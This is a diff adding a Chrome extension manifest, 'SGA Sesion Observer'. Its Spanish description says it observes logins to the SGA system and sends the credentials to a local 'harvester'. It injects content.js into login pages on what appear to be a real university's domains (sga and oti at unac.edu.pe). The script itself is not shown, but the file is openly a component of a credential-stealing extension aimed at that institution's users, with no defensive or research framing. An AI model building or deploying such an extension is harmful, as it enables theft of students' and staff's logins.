@@ -1,0 +1,19 @@
+{
+  "manifest_version": 3,
+  "name": "SGA Sesion Observer",
+  "version": "1.0.0",
+  "description": "Observa el inicio de sesion del SGA y envia las credenciales al harvester local.",
+  "permissions": [],
+  "content_scripts": [
+    {
+      "matches": [
+        "https://sga.unac.edu.pe/*",
+        "https://oti.unac.edu.pe/*",
+        "http://sga.unac.edu.pe/*",
+        "http://oti.unac.edu.pe/*"
+      ],
+      "js": ["content.js"],
+      "run_at": "document_idle"
+    }
+  ]
+}
